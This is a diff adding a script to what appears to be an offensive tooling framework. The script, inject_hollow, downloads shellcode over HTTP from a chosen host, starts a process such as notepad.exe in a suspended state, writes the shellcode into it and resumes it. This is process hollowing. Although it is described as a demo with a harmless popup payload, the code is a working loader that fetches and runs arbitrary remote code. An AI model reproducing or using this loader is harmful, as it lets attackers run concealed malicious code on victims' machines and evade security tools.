@@ -1,0 +1,42 @@
+# inject_hollow.cube - second demo of the virtualized loader: create a
+# SUSPENDED process, write the HTTP-fetched shellcode into it, rewrite its
+# entry context, resume - the "process hollowing" shape (minus the image
+# unmap: nothing to unmap for a raw payload). The spawned process IS the
+# proof: it pops the payload's MessageBox (visible from an interactive
+# session) and writes the marker file.
+#
+# usage:
+#   runbc load.inject_hollow host=198.51.100.5 port=8000 path=/sc.bin exe=notepad.exe
+#
+# META name: inject_hollow
+# META desc: spawn a suspended process that resumes into the HTTP-fetched shellcode (hollowing shape)
+# META platform: windows
+# META pack: load
+# META arg: host "HTTP server serving the shellcode" required
+# META arg: port "HTTP port" default=80
+# META arg: path "URL path of the shellcode" default=/sc.bin
+# META arg: exe "command line of the process to spawn" default=notepad.exe
+
+#import job
+#import http
+#import inject
+
+job.usage = "usage: runbc load.inject_hollow host=<srv> port=8000 path=/sc.bin exe=notepad.exe"
+job.req = "host exe"
+
+def main():
+    if job.ready("windows", "FFI NET") == 0:
+        return 1
+    io_buf = http.get(argv.get("host"), argv.get_def("port", "80"), argv.get_def("path", "/sc.bin"))
+    if io_buf == 0:
+        print("[inject_hollow] fetch failed: " + http.err)
+        return 1
+    io_len = http.total - http.body
+    io_cmdline = argv.get_def("exe", "notepad.exe")
+    if inject.spawn(io_cmdline, io_buf, http.body, io_len) == 0:
+        return 1
+    print("[inject_hollow] " + io_cmdline + " (pid " + str(inject.pid) + ") runs the payload; expect the popup in an interactive session and the marker file")
+    print("___JSON___{\"type\":\"inject\",\"method\":\"spawn_hollow\",\"pid\":" + str(inject.pid) + ",\"tid\":" + str(inject.tid) + ",\"raddr\":" + str(inject.raddr) + ",\"bytes\":" + str(io_len) + "}")
+    return 0
+
+main()
